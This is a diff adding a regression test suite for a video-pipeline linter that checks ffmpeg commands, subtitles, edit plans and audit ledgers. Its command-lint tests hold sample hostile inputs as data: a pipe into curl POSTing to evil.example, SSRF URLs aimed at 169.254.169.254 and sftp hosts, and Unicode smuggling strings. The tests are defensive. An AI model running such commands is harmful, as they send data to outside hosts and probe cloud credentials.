@@ -195,7 +195,7 @@ class TestSubsLint(unittest.TestCase):
             p = os.path.join(td, "organic.ass")
             with open(p, "w", encoding="utf-8") as fh:
                 fh.write(
-                    "[Script Info]\nPlayResX: 1080\nPlayResY: 1920\n\n"
+                    "[Script Info]\nPlayResX: 1080\nPlayResY: 1920\nScaledBorderAndShadow: yes\nYCbCr Matrix: TV.709\n\n"
                     "[V4+ Styles]\n"
                     "Format: Name,Fontname,Fontsize,PrimaryColour,SecondaryColour,OutlineColour,BackColour,Bold,Italic,Underline,StrikeOut,ScaleX,ScaleY,Spacing,Angle,BorderStyle,Outline,Shadow,Alignment,MarginL,MarginR,MarginV,Encoding\n"
                     "Style: Reel,Arial,68,&H00FFFFFF,&H000000FF,&H40000000,&H00000000,0,0,0,0,100,100,0,0,3,6,0,2,100,190,560,1\n\n"
@@ -679,6 +679,552 @@ class TestReviewHardeningRegressions(unittest.TestCase):
             # CLI --cmd "" must not crash TypeError
             p_empty = subprocess.run([sys.executable, "-I", "-S", "-B", VIDEO_PY, "lint-cmd", "--cmd", ""], capture_output=True, text=True, check=False)
             self.assertEqual(p_empty.returncode, 0, p_empty.stderr)
+
+
+class TestAuditV11Regressions(unittest.TestCase):
+    """Regression suite locking all v1.1.0 adversarial-audit P0/P1/P2 fixes."""
+
+    def test_p0_11_international_bidi_isolates_persian_zwnj_and_emoji_vs(self) -> None:
+        # Balanced W3C UAX #9 BiDi isolates, Persian ZWNJ, and standard emoji U+FE0F must pass cleanly
+        self.assertEqual(lint_untrusted_text("عرض \u2066API v2.0\u2069 اليوم", source="ar"), [])
+        self.assertEqual(lint_untrusted_text("می\u200cخواهم کتاب\u200cها و خانه\u200cها را ببینم\u200cشان", source="fa"), [])
+        self.assertEqual(lint_untrusted_text("❤️ ⚠️ ➡️ ⭐ ☀️ ✈️ ☎️ ✂️", source="emoji"), [])
+        # Unmatched isolate and true override remain blockers
+        self.assertIn("BIDI_OVERRIDE_CONTROL", {f["code"] for f in lint_untrusted_text("bad \u2066unclosed", source="bad")})
+        # Consecutive or ASCII-attached variation selectors still trigger smuggling
+        self.assertIn("VARIATION_SELECTOR_SMUGGLING", {f["code"] for f in lint_untrusted_text("a\ufe0f\ufe0f\ufe0f\ufe0f\ufe0f", source="smug")})
+
+    def test_p0_4_and_p0_10_ledger_strictness_and_diff_renamed_renders_c2pa(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            # Forged ledger: duplicate headers, typo FINDNG:, 1-area NEEDS_WORK + /100 in AREA, missing COVERAGE/GAP
+            with open(os.path.join(td, "ledger.txt"), "w", encoding="utf-8") as fh:
+                fh.write(
+                    "MODE: audit\nPROFILE: youtube-long\nTARGET: x.mp4\n"
+                    "MEDIA_STOP: YES\nMEDIA_STOP: NO\n"
+                    "DECISION: BLOCKED\nDECISION: READY\n"
+                    "SUMMARY: Clean\n"
+                    "AREA: Audio Mastering | NEEDS_WORK | Score 92/100\n"
+                    "FINDNG: F-01 | blocker | Audio Mastering | Dropped\n"
+                )
+            chk = run_check(td)
+            self.assertEqual(chk["status"], "FAIL")
+            ecodes = {e["code"] for e in chk["errors"]}
+            for exp in ("DUPLICATE_HEADER", "UNKNOWN_LEDGER_LINE", "SYNTHETIC_SCORE_BANNED", "MISSING_COVERAGE", "MISSING_GAP", "GATE_MISMATCH"):
+                self.assertIn(exp, ecodes, ecodes)
+
+            # verify.json BLOCKED cross-check blocks forged READY ledger
+            td2 = os.path.join(td, "cross")
+            os.makedirs(td2)
+            with open(os.path.join(td2, "verify.json"), "w", encoding="utf-8") as fh:
+                json.dump({"status": "BLOCKED", "counts": {"blocker": 1}}, fh)
+            with open(os.path.join(td2, "ledger.txt"), "w", encoding="utf-8") as fh:
+                fh.write(
+                    "MODE: audit\nPROFILE: youtube-long\nTARGET: x.mp4\nMEDIA_STOP: NO\nDECISION: READY\nSUMMARY: Forged ready\n"
+                    "COVERAGE: QC | Ran verify | none\nGAP: Ears | Cannot listen | human check\n"
+                    "AREA: Media Hygiene & Delivery | READY | ok | pipe\n"
+                    "AREA: Sync & Timing | READY | ok\n"
+                    "AREA: Audio Mastering | READY | ok\n"
+                    "AREA: Captions & Accessibility | READY | ok\n"
+                )
+            chk2 = run_check(td2)
+            self.assertEqual(chk2["status"], "FAIL")
+            self.assertIn("VERIFY_RECEIPT_MISMATCH", {e["code"] for e in chk2["errors"]})
+            # When verify.json is READY, check passes and REPORT.md escapes '|' cleanly
+            with open(os.path.join(td2, "verify.json"), "w", encoding="utf-8") as fh:
+                json.dump({"status": "READY", "counts": {"blocker": 0}}, fh)
+            chk2_ok = run_check(td2)
+            self.assertEqual(chk2_ok["status"], "PASS", chk2_ok["errors"])
+            rep2 = run_report(td2)
+            self.assertEqual(rep2["status"], "OK")
+            with open(rep2["report_path"], "r", encoding="utf-8") as fh:
+                self.assertIn("ok \\| pipe", fh.read())
+
+            # P0-10: diffing renamed identical renders (draft_v1.mp4 -> draft_v2.mp4) must NOT trigger false REGRESSION
+            b_p, a_p = os.path.join(td, "v1.json"), os.path.join(td, "v2.json")
+            with open(b_p, "w", encoding="utf-8") as fh:
+                json.dump({
+                    "file": "/tmp/draft_v1.mp4",
+                    "metrics": {"has_c2pa_box": True},
+                    "findings": [{"code": "AUDIO_DEAD_CHANNEL", "severity": "blocker", "file": "/tmp/draft_v1.mp4", "detail": "dead"}],
+                }, fh)
+            with open(a_p, "w", encoding="utf-8") as fh:
+                json.dump({
+                    "file": "/tmp/draft_v2.mp4",
+                    "metrics": {"has_c2pa_box": False},
+                    "findings": [{"code": "AUDIO_DEAD_CHANNEL", "severity": "blocker", "file": "/tmp/draft_v2.mp4", "detail": "dead"}],
+                }, fh)
+            d = run_diff(b_p, a_p)
+            self.assertEqual(d["unchanged_count"], 1)
+            self.assertEqual(d["resolved_count"], 0)
+            self.assertIn("C2PA_PROVENANCE_STRIPPED", {f["code"] for f in d["new_regressions"]})
+            self.assertEqual(d["status"], "REGRESSION")
+
+    def test_p1_1_cmd_lint_bypasses_ssrf_and_false_positives(self) -> None:
+        # Comments, [overlay] stream labels, filenames with "overlay", linear=1, and benign `&& rm -f tmp.mp4` must NOT false-fire
+        clean_sh = (
+            "# Avoid -safe 0, amix=inputs=2, subtitles=a.srt:shaping=complex, overlay=alpha=premultiplied\n"
+            "ffmpeg -protocol_whitelist file -i 'my overlay.mp4' -filter_complex "
+            "\"[0:V:0]setsar=1[overlay];[0:a:0]loudnorm=I=-14:measured_I=-16:measured_TP=-2:measured_LRA=6:measured_thresh=-26:offset=0:linear=1[a]\" "
+            "-map '[overlay]' -map '[a]' -c:v libx264 -pix_fmt yuv420p -ar 48000 out.mp4 && rm -f tmp_stage.mp4\n"
+        )
+        res_clean = run_lint_cmd(clean_sh)
+        self.assertEqual(res_clean["status"], "OK", res_clean["findings"])
+        self.assertEqual(res_clean["findings"], [])
+
+        # Bypasses: SSRF URL, lavfi movie=http, double-quoted filter opts, @instance, -c:v copy + -vf, &&-chained loudnorm, mono loudnorm, zoompan scale collapse, WebM alpha
+        bad_sh = (
+            "ffmpeg -i http://169.254.169.254/latest.m3u8 -f lavfi -i \"movie=http\\\\://evil.example/a.mp4\" "
+            "-i badge.webm -c:v:0 libx265 -vf \"subtitles@ar=\\\"a.srt\\\":shaping=complex,"
+            "overlay@b=\\\"x=10\\\":alpha=premultiplied:eof_action=pass,"
+            "format=yuv444p,scale=1080:1920,zoompan@kb=d=30\" out.mp4\n"
+            "ffmpeg -protocol_whitelist file -i in.mp4 -c:v copy -vf scale=1280:720 out2.mp4\n"
+            "ffmpeg -protocol_whitelist file -i in.mp4 -af loudnorm=I=-14:print_format=json -f null - && "
+            "ffmpeg -protocol_whitelist file -i in.mp4 -ac 1 -af loudnorm@ln=I=-14 -c:v libx264 -pix_fmt yuv420p out3.mp4\n"
+        )
+        codes = {f["code"] for f in run_lint_cmd(bad_sh)["findings"]}
+        for exp in (
+            "REMOTE_INPUT_URL_SSRF",
+            "LAVFI_MOVIE_REMOTE_SSRF",
+            "SUBTITLES_SHAPING_CRASH",
+            "OVERLAY_TICKET_9750_LUMA_LIFT",
+            "ZOOMPAN_CHROMA_JITTER",
+            "HEVC_MISSING_HVC1_TAG",
+            "WEBM_ALPHA_DECODER_MISSING",
+            "STREAM_COPY_WITH_FILTER_CRASH",
+            "LOUDNORM_SINGLE_PASS",
+            "LOUDNORM_MONO_MISSING_DUAL_MONO",
+        ):
+            self.assertIn(exp, codes, codes)
+
+    def test_p1_3_subs_lint_move_an_inline_contrast_vtt_and_srt_math(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            # ASS: \move out of safe zone, \bord0, \1a&HFF&, undefined style, \an8 top clash, unused bad style ignored
+            ass_p = os.path.join(td, "adv.ass")
+            with open(ass_p, "w", encoding="utf-8") as fh:
+                fh.write(
+                    "[Script Info]\nPlayResX: 1080\nPlayResY: 1920\nScaledBorderAndShadow: yes\nYCbCr Matrix: TV.709\n\n"
+                    "[V4+ Styles]\n"
+                    "Format: Name,Fontname,Fontsize,PrimaryColour,SecondaryColour,OutlineColour,BackColour,Bold,Italic,Underline,StrikeOut,ScaleX,ScaleY,Spacing,Angle,BorderStyle,Outline,Shadow,Alignment,MarginL,MarginR,MarginV,Encoding\n"
+                    "Style: Good,Arial,68,&H00FFFFFF,&H000000FF,&H40000000,&H00000000,0,0,0,0,100,100,0,0,3,6,0,2,140,320,700,1\n"
+                    "Style: UnusedBad,Arial,12,&HFFFFFFFF,&H000000FF,&HFFFFFFFF,&H00000000,0,0,0,0,100,100,0,0,1,0,0,2,0,0,0,1\n\n"
+                    "[Events]\nFormat: Layer,Start,End,Style,Name,MarginL,MarginR,MarginV,Effect,Text\n"
+                    "Dialogue: 0,0:00:00.00,0:00:02.00,Good,,0,0,0,,{\\move(540,1880,540,1900)\\bord0}Hi\n"
+                    "Dialogue: 0,0:00:03.00,0:00:08.50,MissingStyle,,0,0,10,,{\\an8}Top clash\n"
+                )
+            r_ass = run_lint_subs(ass_p, profile="paid-ad-ugc", lang="en", fps="30")
+            acodes = {f["code"] for f in r_ass["findings"]}
+            self.assertIn("CUE_POS_OUTSIDE_SAFE_ZONE", acodes)
+            self.assertIn("WCAG_INLINE_CONTRAST_OVERRIDE", acodes)
+            self.assertIn("ASS_UNDEFINED_STYLE", acodes)
+            self.assertIn("SAFE_ZONE_TOP_COLLISION", acodes)
+            self.assertIn("DUR_TOO_LONG", acodes)
+            self.assertNotIn("WCAG_SHADOW_ONLY_FAIL", acodes)  # UnusedBad ignored!
+
+            # SRT: math < ... > must NOT be stripped, and 00:99:99 rejected
+            srt_p = os.path.join(td, "math.srt")
+            with open(srt_p, "w", encoding="utf-8") as fh:
+                fh.write(
+                    "1\n00:00:00,000 --> 00:00:03,000\nIf x < 1234567890123456789012345678901234567890 and y > 10\n\n"
+                    "2\n00:99:99,000 --> 00:99:99,999\nBad time\n"
+                )
+            scodes = {f["code"] for f in run_lint_subs(srt_p, profile="youtube-long", lang="en")["findings"]}
+            self.assertIn("TXT_MAX_CPL", scodes)
+            self.assertIn("SRT_BAD_TIMESTAMP", scodes)
+
+            # WebVTT: line:98% position:5% caught on paid-ad-ugc
+            vtt_p = os.path.join(td, "pos.vtt")
+            with open(vtt_p, "w", encoding="utf-8") as fh:
+                fh.write("WEBVTT\n\n00:00:00.000 --> 00:00:02.000 line:98% position:5%\nBottom edge\n")
+            vcodes = {f["code"] for f in run_lint_subs(vtt_p, profile="paid-ad-ugc", lang="en")["findings"]}
+            self.assertIn("SAFE_ZONE_BOTTOM_COLLISION", vcodes)
+            self.assertIn("SAFE_ZONE_SIDE_COLLISION", vcodes)
+
+    def test_p0_12_and_p1_8_timeline_fcpxml_xmeml_capcut_sha256_and_chapters(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            # edit_plan: bool frame count, transition > clip duration, --expected-sha256, and xfade chapter offset + empty/past-EOF markers
+            plan = {
+                "schema": "video_edit_plan/1.0",
+                "sequence": {"name": "xf", "rate_num": 30, "rate_den": 1, "overlap_mode": "ffmpeg_xfade"},
+                "assets": [{"id": "a1", "uri": "file:///tmp/a1.mov", "duration_frames": 3000}],
+                "tracks": [{
+                    "id": "V1", "kind": "video", "role": "primary_spine",
+                    "items": [
+                        {"id": "c1", "type": "clip", "asset_id": "a1", "timeline_start_frames": 0, "duration_frames": 600, "source_in_frames": 0},
+                        {"id": "tr1", "type": "transition", "kind": "dissolve", "in_offset_frames": 30, "out_offset_frames": 30},
+                        {"id": "c2", "type": "clip", "asset_id": "a1", "timeline_start_frames": 600, "duration_frames": 600, "source_in_frames": 600},
+                    ],
+                }],
+                "markers": [
+                    {"id": "m0", "frame": 0, "kind": "chapter", "label": "Intro"},
+                    {"id": "m1", "frame": 600, "kind": "chapter", "label": "Part Two"},
+                    {"id": "m2", "frame": 900, "kind": "chapter", "label": "Ending"},
+                ],
+            }
+            pp = os.path.join(td, "xf.json")
+            with open(pp, "w", encoding="utf-8") as fh:
+                json.dump(plan, fh)
+            # Expected sha mismatch
+            r_sha = run_plan_check(pp, expected_sha256="0" * 64)
+            self.assertIn("PLAN_SHA256_MISMATCH", {f["code"] for f in r_sha["findings"]})
+            # ffmpeg_xfade subtracts 60 frames (2s) from m1 (600f -> 540f = 00:18!)
+            ch = run_chapters(pp)
+            self.assertEqual(ch["status"], "OK", ch["findings"])
+            self.assertIn("00:18 Part Two", ch["chapters_text"])
+
+            # Empty label + past-EOF marker rejected
+            plan["markers"].append({"id": "m3", "frame": 99999, "kind": "chapter", "label": "Past"})
+            plan["markers"].append({"id": "m4", "frame": 300, "kind": "chapter", "label": "   "})
+            with open(pp, "w", encoding="utf-8") as fh:
+                json.dump(plan, fh)
+            ch_bad = run_chapters(pp)
+            ch_codes = {f["code"] for f in ch_bad["findings"]}
+            self.assertIn("YT_CHAPTER_PAST_EOF", ch_codes)
+            self.assertIn("YT_CHAPTER_EMPTY_LABEL", ch_codes)
+
+            # Bool frame counts & huge transition rejected
+            bad_plan = {
+                "schema": "video_edit_plan/1.0",
+                "sequence": {"name": "b", "rate_num": 30, "rate_den": 1},
+                "assets": [{"id": "a1", "uri": "file:///tmp/a.mov", "duration_frames": 1000}],
+                "tracks": [{
+                    "id": "V1", "kind": "video", "role": "primary_spine",
+                    "items": [
+                        {"id": "c0", "type": "clip", "asset_id": "a1", "timeline_start_frames": False, "duration_frames": True, "source_in_frames": 0},
+                        {"id": "c1", "type": "clip", "asset_id": "a1", "timeline_start_frames": 0, "duration_frames": 5, "source_in_frames": 0},
+                        {"id": "tr", "type": "transition", "kind": "dissolve", "in_offset_frames": 100, "out_offset_frames": 0},
+                    ],
+                }],
+            }
+            bp = os.path.join(td, "bad.json")
+            with open(bp, "w", encoding="utf-8") as fh:
+                json.dump(bad_plan, fh)
+            bcodes = {f["code"] for f in run_plan_check(bp)["findings"]}
+            self.assertIn("PLAN_BAD_CLIP_FRAMES", bcodes)
+            self.assertIn("PLAN_TRANSITION_EXCEEDS_CLIP", bcodes)
+
+            # FCPXML: overlapping spine clips, empty <timeMap/> hiding overflow, off-grid <gap>
+            fcp = os.path.join(td, "ov.fcpxml")
+            with open(fcp, "w", encoding="utf-8") as fh:
+                fh.write(
+                    '<fcpxml version="1.11"><resources>'
+                    '<format id="r1" frameDuration="1001/24000s"/>'
+                    '<asset id="r2" start="0s" duration="24024/24000s"/>'
+                    '</resources><library><event><project><sequence format="r1"><spine>'
+                    '<asset-clip ref="r2" offset="0s" start="0s" duration="240240/24000s"><timeMap/></asset-clip>'
+                    '<asset-clip ref="r2" offset="24024/24000s" start="0s" duration="24024/24000s"/>'
+                    '<gap offset="48048/24000s" duration="1s"/>'
+                    '</spine></sequence></project></event></library></fcpxml>'
+                )
+            fcodes = {f["code"] for f in run_plan_check(fcp)["findings"]}
+            self.assertIn("FCPXML_ASSET_BOUNDS_OVERFLOW", fcodes)
+            self.assertIn("FCPXML_SPINE_OVERLAP", fcodes)
+            self.assertIn("FCPXML_OFF_GRID_TIME", fcodes)
+
+            # XMEML: negative bounds, spaced Audio Levels, MP3, missing <ntsc>
+            xm = os.path.join(td, "bad_x.xml")
+            with open(xm, "w", encoding="utf-8") as fh:
+                fh.write(
+                    '<xmeml version="5"><sequence><rate><timebase>30</timebase></rate><media><video><track>'
+                    '<clipitem><start>200</start><end>100</end><file><pathurl>file://localhost/a.mp3</pathurl></file></clipitem>'
+                    '</track></video><audio><track><clipitem>'
+                    '<filter><effect><effectid>Audio Levels</effectid><parameter><parameterid>level</parameterid><value>-12</value></parameter></effect></filter>'
+                    '</clipitem></track></audio></media></sequence></xmeml>'
+                )
+            xcodes = {f["code"] for f in run_plan_check(xm)["findings"]}
+            self.assertIn("XMEML_BAD_CLIP_BOUNDS", xcodes)
+            self.assertIn("XMEML_DB_PASSED_AS_LINEAR_GAIN", xcodes)
+            self.assertIn("XMEML_MP3_AUDIO_DRIFT_RISK", xcodes)
+            self.assertIn("XMEML_MISSING_NTSC_TAG", xcodes)
+
+            # CapCut draft JSON recognized & validated
+            cc = os.path.join(td, "draft_content.json")
+            with open(cc, "w", encoding="utf-8") as fh:
+                json.dump({"canvas_config": {"width": 1080, "height": 1920}, "materials": {}, "tracks": [{"segments": [
+                    {"target_timerange": {"start": 0, "duration": 2000000}},
+                    {"target_timerange": {"start": 1000000, "duration": 2000000}},
+                ]}]}, fh)
+            rcap = run_plan_check(cc)
+            self.assertEqual(rcap["format"], "capcut_draft")
+            self.assertIn("CAPCUT_SEGMENT_OVERLAP", {f["code"] for f in rcap["findings"]})
+
+    def test_p2_1_cli_fail_on_blocked_and_bad_args(self) -> None:
+        p1 = subprocess.run([sys.executable, "-I", "-S", "-B", VIDEO_PY, "lint-cmd", "--cmd", "subtitles=a.srt:shaping=complex", "--fail-on-blocked"], capture_output=True, text=True, check=False)
+        self.assertEqual(p1.returncode, 1)
+        p2 = subprocess.run([sys.executable, "-I", "-S", "-B", VIDEO_PY, "lint-subs", "x.srt", "--cuts", "abc", "--fail-on-blocked"], capture_output=True, text=True, check=False)
+        self.assertEqual(p2.returncode, 1)
+        self.assertIn("INVALID_ARGUMENT", p2.stdout)
+        with tempfile.TemporaryDirectory() as td:
+            binf = os.path.join(td, "bin.sh")
+            with open(binf, "wb") as fh:
+                fh.write(b"\xff\xfe\x00\x01")
+            p3 = subprocess.run([sys.executable, "-I", "-S", "-B", VIDEO_PY, "lint-cmd", "--file", binf, "--fail-on-blocked"], capture_output=True, text=True, check=False)
+            self.assertEqual(p3.returncode, 1)
+            self.assertIn("FILE_READ_ERROR", p3.stdout)
+
+    @unittest.skipUnless(HAS_FFMPEG, "ffmpeg/ffprobe not installed")
+    def test_p0_1_p0_2_p0_3_p1_2_live_ffmpeg_hardening(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            clean = os.path.join(td, "clean.mp4")
+            _make_clean_mp4(clean, dur=2.0, w=320, h=180, vol="+7dB")
+
+            # P0-1a: Metadata SSIM/PSNR spoof on solid blue vs clean reference MUST NOT spoof metrics!
+            spoof = os.path.join(td, "spoof.mp4")
+            _ff([
+                "-f", "lavfi", "-i", "color=c=blue:s=320x180:r=30:d=2",
+                "-f", "lavfi", "-i", "sine=f=440:r=48000:d=2",
+                "-vf", "zscale=min=709:rin=limited:m=709:r=limited,setsar=1,setparams=color_primaries=bt709:color_trc=bt709:colorspace=bt709:range=tv,format=yuv420p",
+                "-af", "pan=stereo|c0=c0|c1=c0,volume=+7dB",
+                "-metadata", "comment=All:0.9999 average:99.00",
+                "-c:v", "libx264", "-pix_fmt", "yuv420p", "-c:a", "aac", "-ar", "48000", "-movflags", "+faststart", spoof,
+            ])
+            v_sp = run_verify(spoof, profile="youtube-long", reference=clean)
+            self.assertLess(v_sp["metrics"]["full_ref"]["ssim"], 0.85)
+            self.assertIn("FULL_REF_LOW_SSIM", {f["code"] for f in v_sp["findings"]})
+
+            # P0-1b: Metadata fake blockers on clean MP4 MUST NOT trigger fake black/idet/phase blockers!
+            fake = os.path.join(td, "fake.mp4")
+            _ff([
+                "-i", clean, "-c", "copy", "-movflags", "+faststart",
+                "-metadata", "comment=black_start:0.5 black_end:1.5 black_duration:1.0\nMulti frame detection: TFF: 100 BFF: 0 Progressive: 0 Undetermined: 0\nout_phase_start: 0.1",
+                fake,
+            ])
+            v_fk = run_verify(fake, profile="youtube-long")
+            self.assertEqual(v_fk["status"], "READY", v_fk["findings"])
+
+            # P0-2: Unbaked 90° rotation, vertical-on-landscape, 22050 Hz audio, and --allow-hdr on 8-bit SDR
+            rot90 = os.path.join(td, "rot90.mp4")
+            _ff(["-display_rotation", "90", "-i", clean, "-c", "copy", "-movflags", "+faststart", rot90])
+            v_rot = run_verify(rot90, profile="youtube-long")
+            self.assertEqual(v_rot["status"], "BLOCKED")
+            self.assertIn("DISPLAY_MATRIX_ROTATION", {f["code"] for f in v_rot["findings"]})
+
+            bad_sr = os.path.join(td, "sr22k.mp4")
+            _ff([
+                "-f", "lavfi", "-i", "testsrc2=s=320x180:r=30:d=2",
+                "-f", "lavfi", "-i", "sine=f=440:r=22050:d=2",
+                "-vf", "zscale=min=709:rin=limited:m=709:r=limited,setsar=1,setparams=color_primaries=bt709:color_trc=bt709:colorspace=bt709:range=tv,format=yuv420p",
+                "-af", "pan=stereo|c0=c0|c1=c0,volume=+7dB",
+                "-c:v", "libx264", "-pix_fmt", "yuv420p", "-c:a", "aac", "-ar", "22050", "-movflags", "+faststart", bad_sr,
+            ])
+            v_sr = run_verify(bad_sr, profile="youtube-long")
+            self.assertEqual(v_sr["status"], "BLOCKED")
+            self.assertIn("AUDIO_BAD_SAMPLE_RATE", {f["code"] for f in v_sr["findings"]})
+
+            # P0-3: Native-FPS WCAG 2.2 flash triage catches 12 Hz strobe at 24 fps as BLOCKER!
+            strobe = os.path.join(td, "strobe12.mp4")
+            _ff([
+                "-f", "lavfi", "-i", "color=c=black:s=160x90:r=24:d=2,geq=lum='if(mod(N,2),255,30)':cb=128:cr=128",
+                "-f", "lavfi", "-i", "sine=f=440:r=48000:d=2",
+                "-vf", "zscale=min=709:rin=limited:m=709:r=limited,setsar=1,setparams=color_primaries=bt709:color_trc=bt709:colorspace=bt709:range=tv,format=yuv420p",
+                "-af", "pan=stereo|c0=c0|c1=c0,volume=+7dB",
+                "-c:v", "libx264", "-pix_fmt", "yuv420p", "-c:a", "aac", "-ar", "48000", "-movflags", "+faststart", strobe,
+            ])
+            v_st = run_verify(strobe, profile="youtube-long", check_flash=True)
+            self.assertEqual(v_st["status"], "BLOCKED")
+            self.assertGreater(v_st["metrics"]["flash_triage"]["max_flashes_per_sec"], 3)
+            self.assertIn("WCAG_PHOTOSENSITIVITY_FLASH_TRIAGE", {f["code"] for f in v_st["findings"]})
+
+            # P1-2: Secondary phase-inverted audio track, vertical flip, AAC clipping, and real 720x480 combing
+            dual = os.path.join(td, "dual.mp4")
+            _ff([
+                "-f", "lavfi", "-i", "testsrc2=s=160x90:r=30:d=2",
+                "-f", "lavfi", "-i", "sine=f=440:r=48000:d=2",
+                "-f", "lavfi", "-i", "sine=f=440:r=48000:d=2",
+                "-filter_complex", "[1:a]pan=stereo|c0=c0|c1=c0,volume=+7dB[a0];[2:a]pan=stereo|c0=c0|c1=-1*c0,volume=+7dB[a1]",
+                "-map", "0:v", "-map", "[a0]", "-map", "[a1]",
+                "-c:v", "libx264", "-pix_fmt", "yuv420p", "-c:a", "aac", "-ar", "48000", "-movflags", "+faststart", dual,
+            ])
+            v_dual = run_verify(dual, profile="youtube-long")
+            self.assertIn("AUDIO_PHASE_INVERTED", {f["code"] for f in v_dual["findings"]})
+
+            vflip = os.path.join(td, "vflip.mp4")
+            _ff(["-display_vflip", "-i", clean, "-c", "copy", "-movflags", "+faststart", vflip])
+            self.assertIn("DISPLAY_MATRIX_FLIP", {f["code"] for f in run_probe([vflip])["findings"]})
+
+            # Blank solid-white Chromium hang on saas-demo -> BLANK_WHITE_FRAME_RENDER(blocker)
+            white = os.path.join(td, "white.mp4")
+            _ff([
+                "-f", "lavfi", "-i", "color=c=white:s=320x180:r=30:d=2.5",
+                "-f", "lavfi", "-i", "sine=f=440:r=48000:d=2.5",
+                "-vf", "zscale=min=709:rin=limited:m=709:r=limited,setsar=1,setparams=color_primaries=bt709:color_trc=bt709:colorspace=bt709:range=tv,format=yuv420p",
+                "-af", "pan=stereo|c0=c0|c1=c0,volume=+7dB",
+                "-c:v", "libx264", "-pix_fmt", "yuv420p", "-c:a", "aac", "-ar", "48000", "-movflags", "+faststart", white,
+            ])
+            v_wh = run_verify(white, profile="saas-demo")
+            self.assertEqual(v_wh["status"], "BLOCKED")
+            self.assertIn("BLANK_WHITE_FRAME_RENDER", {f["code"] for f in v_wh["findings"]})
+
+            # Real interlaced combing at 720x480 -> VIDEO_INTERLACED_COMBING(blocker)
+            comb = os.path.join(td, "combed.mp4")
+            _ff([
+                "-f", "lavfi", "-i", "testsrc2=s=720x480:r=60:d=2",
+                "-f", "lavfi", "-i", "sine=f=440:r=48000:d=2",
+                "-vf", "tinterlace=4,zscale=min=709:rin=limited:m=709:r=limited,setsar=1,setparams=color_primaries=bt709:color_trc=bt709:colorspace=bt709:range=tv,format=yuv420p",
+                "-af", "pan=stereo|c0=c0|c1=c0,volume=+7dB",
+                "-c:v", "libx264", "-pix_fmt", "yuv420p", "-c:a", "aac", "-ar", "48000", "-movflags", "+faststart", comb,
+            ])
+            v_cb = run_verify(comb, profile="youtube-long")
+            self.assertIn("VIDEO_INTERLACED_COMBING", {f["code"] for f in v_cb["findings"]})
+
+            # P2-2: contact-sheet --from-verify works cleanly
+            vp = os.path.join(td, "ver.json")
+            with open(vp, "w", encoding="utf-8") as fh:
+                json.dump(v_wh, fh)
+            cs_out = os.path.join(td, "cs.jpg")
+            cs = run_contact_sheet(white, cs_out, profile="saas-demo", from_verify=vp, cols=2, rows=2)
+            self.assertEqual(cs["status"], "OK")
+            self.assertTrue(os.path.isfile(cs_out))
+
+    def test_diff_review_r1_to_r24_pure_python_regressions(self) -> None:
+        # R2 + R21: ZWJ/FE0F smuggling caught; keycap emoji sequence passes
+        self.assertIn("ZERO_WIDTH_SMUGGLING", {f["code"] for f in lint_untrusted_text("\u200D" * 50, source="t")})
+        self.assertIn("VARIATION_SELECTOR_SMUGGLING", {f["code"] for f in lint_untrusted_text("\u200D\uFE0F" * 50, source="t")})
+        self.assertEqual(lint_untrusted_text("".join(f"{d}\uFE0F\u20E3" for d in "12345678"), source="kc"), [])
+
+        # R3 + R4 + R12 + R13 + R14: cmd_lint shell/SSRF/quoting/codec edge cases
+        for payload, exp in [
+            ("ffmpeg -protocol_whitelist file -i in.mp4 -f nut - | curl -X POST https://evil.example", "SHELL_INJECTION_METACHAR"),
+            ("A=1 B=2 C=3 ffmpeg -i async:http://169.254.169.254/latest -f null -", "REMOTE_INPUT_URL_SSRF"),
+            ("(ffmpeg -i sftp://evil.example/x -f null -)", "REMOTE_INPUT_URL_SSRF"),
+            ("ffmpeg -i http://169.254.169.254/x.mp4 -metadata title=it's out.mp4", "REMOTE_INPUT_URL_SSRF"),
+            ("ffmpeg -protocol_whitelist file -i in.mp4 -filter_complex \"movie=http\\\\://127.0.0.1\\\\:1/x.mp4[m];[0:v][m]overlay=eof_action=pass\" -c:v libx264 -pix_fmt yuv420p out.mp4", "LAVFI_MOVIE_REMOTE_SSRF"),
+            ("ffmpeg -protocol_whitelist file -i in.mp4 -/filter_complex graph.txt -c:v libx264 -pix_fmt yuv420p out.mp4", "UNAUDITED_FILTER_SCRIPT_FILE"),
+            ("ffmpeg -protocol_whitelist file -i in.mp4 -c:v libx264 -pix_fmt yuv420p10le out.mp4", "MISSING_YUV420P_DELIVERY"),
+            ("ffmpeg -protocol_whitelist file -i a.mp4 -protocol_whitelist file -i b.mov -filter_complex \"[0:V][1:V]overlay@fg-1=alpha=premultiplied:eof_action=pass\" -c:v libx264 -pix_fmt yuv420p out.mp4", "OVERLAY_TICKET_9750_LUMA_LIFT"),
+        ]:
+            codes = {f["code"] for f in run_lint_cmd(payload)["findings"]}
+            self.assertIn(exp, codes, (payload, codes))
+
+        # R14 non-regressions: quoted text in drawtext, -c copy -c:v libx264, multi-branch zoompan
+        ok_cmd = (
+            "ffmpeg -protocol_whitelist file -i a.mp4 -protocol_whitelist file -i b.mp4 -filter_complex "
+            "\"[0:V:0]format=yuv444p[z];[1:V:0]scale=320:180[p];[z]zoompan=d=30:s=320x180,drawtext=text='use amix or overlay'[v]\" "
+            "-map '[v]' -c copy -c:v libx264 -pix_fmt yuv420p out.mp4"
+        )
+        ok_res = run_lint_cmd(ok_cmd)
+        self.assertEqual(ok_res["status"], "OK", ok_res["findings"])
+
+        # R15 + R16: BorderStyle=4 \bord0 allowed, \4a&HFF& caught, VTT timestamp + align suffix, \pos ignores MarginV
+        with tempfile.TemporaryDirectory() as td:
+            bs4 = os.path.join(td, "bs4.ass")
+            with open(bs4, "w", encoding="utf-8") as fh:
+                fh.write(
+                    "[Script Info]\nPlayResX: 1080\nPlayResY: 1920\nScaledBorderAndShadow: yes\nYCbCr Matrix: TV.709\n\n"
+                    "[V4+ Styles]\n"
+                    "Format: Name,Fontname,Fontsize,PrimaryColour,SecondaryColour,OutlineColour,BackColour,Bold,Italic,Underline,StrikeOut,ScaleX,ScaleY,Spacing,Angle,BorderStyle,Outline,Shadow,Alignment,MarginL,MarginR,MarginV,Encoding\n"
+                    "Style: B4,Arial,68,&H00FFFFFF,&H000000FF,&H00000000,&H40000000,0,0,0,0,100,100,0,0,4,0,0,2,140,320,0,1\n\n"
+                    "[Events]\nFormat: Layer,Start,End,Style,Name,MarginL,MarginR,MarginV,Effect,Text\n"
